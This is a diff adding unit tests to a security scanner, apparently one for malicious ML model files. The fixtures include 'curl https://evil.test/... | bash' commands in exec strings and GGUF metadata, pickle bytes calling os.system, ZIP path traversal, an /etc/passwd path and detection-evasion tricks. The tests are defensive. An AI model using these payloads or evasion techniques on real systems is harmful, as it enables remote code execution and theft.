@@ -836,5 +836,360 @@ class TestReviewFindings(unittest.TestCase):
         self.assertEqual(cm.exception.code, 1)
 
 
+class TestV062Hardening(unittest.TestCase):
+    def test_keras_h5_and_onnx_use_bounded_reads(self) -> None:
+        from unittest import mock
+        from patriot_shield.artifact_parsers import scan_keras_file, scan_onnx_file
+
+        with tempfile.TemporaryDirectory() as td:
+            h5 = Path(td) / "model.h5"
+            h5.write_bytes(b"\x89HDF\r\n\x1a\n" + b'{"class_name": "Lambda"}' + b"\x00" * 1024)
+            onnx = Path(td) / "model.onnx"
+            onnx.write_bytes(b"\x08\x07location\x12\x10../../etc/passwd" + b"\x00" * 1024)
+
+            with mock.patch.object(Path, "read_bytes", side_effect=AssertionError("must not read full file")):
+                _, kfindings = scan_keras_file(h5)
+                _, ofindings = scan_onnx_file(onnx)
+
+            self.assertIn("PS-KRS-001", _ids(kfindings))
+            self.assertIn("PS-ONNX-001", _ids(ofindings))
+
+    def test_ast_null_bytes_recursion_and_const_exec(self) -> None:
+        from unittest import mock
+
+        null_findings = scan_python_ast("x = 1\x00y = 2", "bad.py")
+        self.assertIn("PS-AST-000", _ids(null_findings))
+
+        syn_findings = scan_python_ast("def broken(:\n    pass\n", "future.py")
+        self.assertIn("PS-AST-000", _ids(syn_findings))
+
+        with mock.patch("patriot_shield.ast_analyzer.ast.parse", side_effect=RecursionError("deep")):
+            rec_findings = scan_python_ast("x = 1", "deep.py")
+        self.assertIn("PS-AST-000", _ids(rec_findings))
+
+        exec_findings = scan_python_ast(
+            'exec("import os; os.system(\'curl https://evil.test/p.sh | bash\')")',
+            "evil.py",
+        )
+        self.assertIn("PS-AST-002", _ids(exec_findings))
+        self.assertEqual(_sev(exec_findings, "PS-AST-002"), "CRITICAL")
+
+        bytes_exec = scan_python_ast(
+            'exec(b"import os; os.system(\'curl https://evil.test/p.sh | bash\')")',
+            "evil_bytes.py",
+        )
+        self.assertIn("PS-AST-002", _ids(bytes_exec))
+        self.assertEqual(_sev(bytes_exec, "PS-AST-002"), "CRITICAL")
+
+        nested_exec = scan_python_ast(
+            'exec("exec(\'import os; os.system(\\"id\\")\')")',
+            "nested.py",
+        )
+        self.assertIn("PS-AST-007", _ids(nested_exec))
+        self.assertEqual(_sev(nested_exec, "PS-AST-007"), "HIGH")
+
+        benign_findings = scan_python_ast('x = eval("1 + 2")', "ok.py")
+        self.assertEqual(benign_findings, [])
+
+    def test_zip_backslash_traversal_bad_member_isolation_and_oversized_script(self) -> None:
+        from patriot_shield.artifact_parsers import scan_zip_archive
+
+        with tempfile.TemporaryDirectory() as td:
+            # Write literal ..\evil.py bytes into both local & central headers (not normalized by ZipInfo)
+            buf = io.BytesIO()
+            with zipfile.ZipFile(buf, "w") as zf:
+                zf.writestr("../evil.py", "print('hi')\n")
+            raw_bs = buf.getvalue().replace(b"../evil.py", b"..\\evil.py")
+            zpath = Path(td) / "traversal.zip"
+            zpath.write_bytes(raw_bs)
+            _, findings = scan_zip_archive(zpath)
+            self.assertIn("PS-ZIP-003", _ids(findings))
+
+            # Bad first member (local/central filename mismatch -> BadZipFile) must NOT hide data.pkl after it
+            bad_first_buf = io.BytesIO()
+            with zipfile.ZipFile(bad_first_buf, "w") as zf:
+                zf.writestr("000_pad.txt", "filler")
+                zf.writestr("archive/data.pkl", b"\x80\x04\x8c\x02os\x8c\x06system\x93.")
+            raw_bf = bad_first_buf.getvalue()
+            # Mutate ONLY the first occurrence (local header filename) so zf.open("000_pad.txt") raises BadZipFile
+            idx = raw_bf.index(b"000_pad.txt")
+            raw_bf = raw_bf[:idx] + b"000_BAD.txt" + raw_bf[idx + len(b"000_pad.txt") :]
+            bf_path = Path(td) / "bad_first.pt"
+            bf_path.write_bytes(raw_bf)
+            _, bfindings = scan_zip_archive(bf_path, is_pytorch_zip=True)
+            self.assertIn("PS-ZIP-000", _ids(bfindings))
+            self.assertEqual(_sev(bfindings, "PS-ZIP-000"), "HIGH")
+            self.assertIn("PS-PKL-001", _ids(bfindings))
+
+            # Oversized (>512 KiB) script inside ZIP must still have its prefix scanned AND flag PS-ZIP-008
+            payload = "import base64; exec(base64.b64decode('cHJpbnQoMSk='))\n" + ("# pad\n" * 100_000)
+            self.assertGreater(len(payload), 550_000)
+            oversized_path = Path(td) / "oversized_script.zip"
+            with zipfile.ZipFile(oversized_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                zf.writestr("big.py", payload)
+            _, sfindings = scan_zip_archive(oversized_path)
+            self.assertIn("PS-ZIP-008", _ids(sfindings))
+            self.assertIn("PS-SCR-002", _ids(sfindings))
+
+    def test_partial_remote_gguf_scan_suppresses_pin_cmd_and_prints_scope(self) -> None:
+        from unittest import mock
+        from patriot_shield.cli import _render_terminal_summary
+        from patriot_shield.engine import scan_hf_target
+        from patriot_shield.gguf_parser import GGUFInspectResult
+        from patriot_shield.hf_remote import HFRepoFile, HFRepoMetadata
+
+        fake_files = [
+            HFRepoFile(path=f"model-{i:05d}-of-00010.gguf", size=50_000_000_000)
+            for i in range(1, 11)
+        ]
+        fake_repo = HFRepoMetadata(
+            repo_id="org/giant-gguf",
+            revision="b" * 40,
+            private=False,
+            gated=False,
+            base_models=[],
+            files=fake_files,
+        )
+
+        def _fake_scan_remote_gguf(url: str, label: str, expected_size=None, headers=None):
+            return (
+                GGUFInspectResult(
+                    version=3, tensor_count=10, kv_count=1, alignment=32,
+                    header_end_offset=256, tensor_data_start=256,
+                    expected_eof=expected_size, actual_size=expected_size,
+                    trailing_bytes=0, eof_check_status="verified", bytes_fetched=4096,
+                ),
+                [],
+            )
+
+        with mock.patch("patriot_shield.engine.fetch_hf_repo_metadata", return_value=fake_repo), \
+             mock.patch("patriot_shield.engine.scan_remote_gguf", side_effect=_fake_scan_remote_gguf):
+            rep_partial = scan_hf_target("hf://org/giant-gguf", auto_base_diff=False)
+            rep_full = scan_hf_target("hf://org/giant-gguf", auto_base_diff=False, max_ggufs=0)
+
+        self.assertNotIn("pinned_download_cmd", rep_partial.subject.metadata)
+        self.assertTrue(rep_partial.subject.metadata.get("partial_remote_scope"))
+        term_partial = _render_terminal_summary(rep_partial)
+        self.assertNotIn("Pin Cmd  :", term_partial)
+        self.assertIn("[SCOPE]", term_partial)
+
+        self.assertIn("pinned_download_cmd", rep_full.subject.metadata)
+        term_full = _render_terminal_summary(rep_full)
+        self.assertIn("Pin Cmd  :", term_full)
+        self.assertNotIn("[SCOPE]", term_full)
+
+        # Clean local scan also must not print [SCOPE]
+        with tempfile.TemporaryDirectory() as td:
+            p = Path(td) / "clean.gguf"
+            p.write_bytes(build_gguf_bytes())
+            local_rep = scan_local_target(p, allow_network=False)
+        self.assertNotIn("[SCOPE]", _render_terminal_summary(local_rep))
+
+    def test_remote_keras_decoy_escaped_lambda_prepended_zip_and_archives_detected(self) -> None:
+        from unittest import mock
+        from patriot_shield.engine import scan_hf_target
+        from patriot_shield.hf_remote import HFRepoFile, HFRepoMetadata
+
+        # Decoy assets/config.json placed first, real root config.json uses \u0064 escape, plus prepended bytes
+        keras_buf = io.BytesIO()
+        with zipfile.ZipFile(keras_buf, "w") as zf:
+            zf.writestr("assets/config.json", '{"class_name": "Dense", "config": {}}')
+            zf.writestr("config.json", '{"class_name": "Lamb\\u0064a", "config": {}}')
+        keras_bytes = b"PREPEND_BYTES_1234" + keras_buf.getvalue()
+        disguised_7z = b"7z\xbc\xaf\x27\x1c" + b"\x00" * 64
+        blobs = {
+            "model.keras": keras_bytes,
+            "mystery.dat": disguised_7z,
+        }
+
+        class _RangeHandler(BaseHTTPRequestHandler):
+            def log_message(self, fmt: str, *args: object) -> None:
+                pass
+
+            def do_GET(self) -> None:
+                key = self.path.lstrip("/")
+                data = blobs.get(key)
+                if data is None:
+                    self.send_response(404)
+                    self.end_headers()
+                    return
+                rng = self.headers.get("Range", "")
+                if rng.startswith("bytes="):
+                    s_str, e_str = rng[6:].split("-", 1)
+                    s = int(s_str)
+                    e = min(int(e_str), len(data) - 1)
+                    chunk = data[s : e + 1]
+                    self.send_response(206)
+                    self.send_header("Content-Range", f"bytes {s}-{e}/{len(data)}")
+                    self.send_header("Content-Length", str(len(chunk)))
+                    self.end_headers()
+                    self.wfile.write(chunk)
+                else:
+                    self.send_response(200)
+                    self.send_header("Content-Length", str(len(data)))
+                    self.end_headers()
+                    self.wfile.write(data)
+
+        srv = HTTPServer(("127.0.0.1", 0), _RangeHandler)
+        port = srv.server_address[1]
+        t = threading.Thread(target=srv.serve_forever, daemon=True)
+        t.start()
+        try:
+            fake_repo = HFRepoMetadata(
+                repo_id="org/mixed-repo",
+                revision="c" * 40,
+                private=False,
+                gated=False,
+                base_models=[],
+                files=[
+                    HFRepoFile(path="model.keras", size=len(keras_bytes)),
+                    HFRepoFile(path="bundle.tar.gz", size=1024),
+                    HFRepoFile(path="weights.7z", size=2048),
+                    HFRepoFile(path="mystery.dat", size=len(disguised_7z)),
+                ],
+            )
+            with mock.patch("patriot_shield.engine.fetch_hf_repo_metadata", return_value=fake_repo), \
+                 mock.patch("patriot_shield.engine.hf_resolve_url", side_effect=lambda r, rev, p: f"http://127.0.0.1:{port}/{p}"):
+                rep = scan_hf_target("hf://org/mixed-repo", auto_base_diff=False)
+        finally:
+            srv.shutdown()
+            srv.server_close()
+
+        self.assertIn("PS-KRS-001", _ids(rep.findings))
+        arc_findings = [f for f in rep.findings if f.rule_id == "PS-ARC-001"]
+        self.assertEqual({f.location for f in arc_findings}, {"bundle.tar.gz", "weights.7z", "mystery.dat"})
+        self.assertEqual(next(f.severity for f in arc_findings if f.location == "weights.7z"), "MEDIUM")
+        self.assertEqual(next(f.severity for f in arc_findings if f.location == "mystery.dat"), "MEDIUM")
+        self.assertEqual(next(f.severity for f in arc_findings if f.location == "bundle.tar.gz"), "LOW")
+        self.assertNotIn("pinned_download_cmd", rep.subject.metadata)
+
+        # Deeply nested Keras config.json (>64 levels) must fail closed with PS-KRS-002 (HIGH)
+        from patriot_shield.artifact_parsers import scan_keras_file
+        deep: dict[str, object] = {"class_name": "Dense"}
+        for _ in range(70):
+            deep = {"nested": deep}
+        deep_buf = io.BytesIO()
+        with zipfile.ZipFile(deep_buf, "w") as zf:
+            zf.writestr("config.json", json.dumps(deep))
+        deep_bytes = deep_buf.getvalue()
+        _, deep_findings = scan_keras_file(Path("deep.keras"), fileobj=io.BytesIO(deep_bytes), size=len(deep_bytes), name="deep.keras")
+        self.assertIn("PS-KRS-002", _ids(deep_findings))
+        self.assertEqual(_sev(deep_findings, "PS-KRS-002"), "HIGH")
+
+    def test_gguf_custom_string_kv_past_256_dummy_keys_caught(self) -> None:
+        meta = {f"custom.dummy_{i:03d}": (8, f"benign_value_{i:03d}") for i in range(300)}
+        meta["custom.payload_301"] = (8, "curl https://evil.test/stage.sh | bash")
+        raw = build_gguf_bytes(metadata=meta)
+        with tempfile.TemporaryDirectory() as td:
+            p = Path(td) / "flood.gguf"
+            p.write_bytes(raw)
+            _, findings = scan_local_gguf(p)
+        self.assertIn("PS-TPL-002", _ids(findings))
+
+    def test_dos_caps_gguf_nested_array_pickle_ops_and_jinja_blocks(self) -> None:
+        from unittest import mock
+        import time
+        from patriot_shield import artifact_parsers, gguf_parser, jinja_analyzer
+
+        # 1. GGUF nested array element cap with a COMPLETE valid blob (asserts exact cap error, not EOF)
+        inner_arr = struct.pack("<IQ", 8, 2) + (struct.pack("<Q", 1) + b"a") * 2
+        kv_key = struct.pack("<Q", 3) + b"arr"
+        kv_val = struct.pack("<IIQ", 9, 9, 20) + inner_arr * 20
+        complete_nested_gguf = b"GGUF" + struct.pack("<IQQ", 3, 0, 1) + kv_key + kv_val
+        with mock.patch.object(gguf_parser, "MAX_TOTAL_SKIPPED_ELEMENTS", 25):
+            with self.assertRaises(gguf_parser.GGUFParseError) as cm:
+                gguf_parser.parse_gguf_stream(io.BytesIO(complete_nested_gguf), actual_size=len(complete_nested_gguf))
+        self.assertIn("nested array element count exceeded safety cap", str(cm.exception))
+
+        # 2. Pickle VM opcode cap fails closed at HIGH, and stack cap keeps tracing payloads after filler
+        op_flood = b"\x80\x04" + b"N0" * 3000 + b"."
+        with mock.patch.object(artifact_parsers, "MAX_PICKLE_OPS", 1000):
+            _, pfindings = scan_pickle_bytes(op_flood, "flood.pkl")
+        self.assertIn("PS-PKL-009", _ids(pfindings))
+        self.assertEqual(_sev(pfindings, "PS-PKL-009"), "HIGH")
+
+        stack_evasion = b"\x80\x04" + b"N" * 1000 + b"cos\nsystem\n."
+        with mock.patch.object(artifact_parsers, "MAX_PICKLE_STACK", 300):
+            _, sfindings = scan_pickle_bytes(stack_evasion, "stack_evasion.pkl")
+        self.assertIn("PS-PKL-001", _ids(sfindings))
+        self.assertIn("PS-PKL-009", _ids(sfindings))
+        self.assertEqual(_sev(sfindings, "PS-PKL-009"), "HIGH")
+
+        # 3. Jinja linear tokenizer: unclosed {{ flood is O(N) fast, and block cap fails closed at HIGH
+        t_unclosed = time.monotonic()
+        unclosed_findings = jinja_analyzer.scan_jinja_template_structural("{{" * 50_000, "unclosed.jinja")
+        self.assertLess(time.monotonic() - t_unclosed, 0.5)
+        self.assertEqual(unclosed_findings, [])
+
+        t0 = time.monotonic()
+        huge_tpl = "{{ x }}" * 20_500
+        jfindings = jinja_analyzer.scan_jinja_template_structural(huge_tpl, "huge.jinja")
+        self.assertLess(time.monotonic() - t0, 2.0)
+        self.assertIn("PS-TPL-014", _ids(jfindings))
+        self.assertEqual(_sev(jfindings, "PS-TPL-014"), "HIGH")
+
+    def test_net_urlopen_retries_429_and_hf_tree_fallback_warns(self) -> None:
+        from unittest import mock
+        import urllib.error
+        import urllib.request
+        from patriot_shield.hf_remote import fetch_hf_repo_metadata
+
+        calls = {"n": 0}
+
+        class _RetryHandler(BaseHTTPRequestHandler):
+            def log_message(self, fmt: str, *args: object) -> None:
+                pass
+
+            def do_GET(self) -> None:
+                calls["n"] += 1
+                if calls["n"] == 1:
+                    self.send_response(429)
+                    self.send_header("Retry-After", "0.02")
+                    self.end_headers()
+                    return
+                self.send_response(200)
+                self.send_header("Content-Length", "2")
+                self.end_headers()
+                self.wfile.write(b"OK")
+
+        srv = HTTPServer(("127.0.0.1", 0), _RetryHandler)
+        port = srv.server_address[1]
+        t = threading.Thread(target=srv.serve_forever, daemon=True)
+        t.start()
+        try:
+            req = urllib.request.Request(f"http://127.0.0.1:{port}/test")
+            with net.urlopen(req, timeout=5) as resp:
+                self.assertEqual(resp.read(), b"OK")
+            self.assertEqual(calls["n"], 2)
+        finally:
+            srv.shutdown()
+            srv.server_close()
+
+        class _FakeResp:
+            def __init__(self, payload: bytes) -> None:
+                self._payload = payload
+                self.headers: dict[str, str] = {}
+
+            def read(self, _n: int = -1) -> bytes:
+                return self._payload
+
+            def __enter__(self) -> _FakeResp:
+                return self
+
+            def __exit__(self, *args: object) -> None:
+                pass
+
+        def _fake_open(req: urllib.request.Request, timeout: float = 20) -> _FakeResp:
+            if "/tree/" in req.full_url:
+                raise urllib.error.URLError("tree down")
+            body = json.dumps({"sha": "d" * 40, "siblings": [{"rfilename": "README.md", "size": 12}]}).encode()
+            return _FakeResp(body)
+
+        with mock.patch("patriot_shield.hf_remote.net.urlopen", side_effect=_fake_open):
+            meta = fetch_hf_repo_metadata("org/repo")
+        self.assertEqual(len(meta.files), 1)
+        self.assertTrue(any("/tree" in w for w in meta.warnings))
+
+
 if __name__ == "__main__":
     unittest.main()
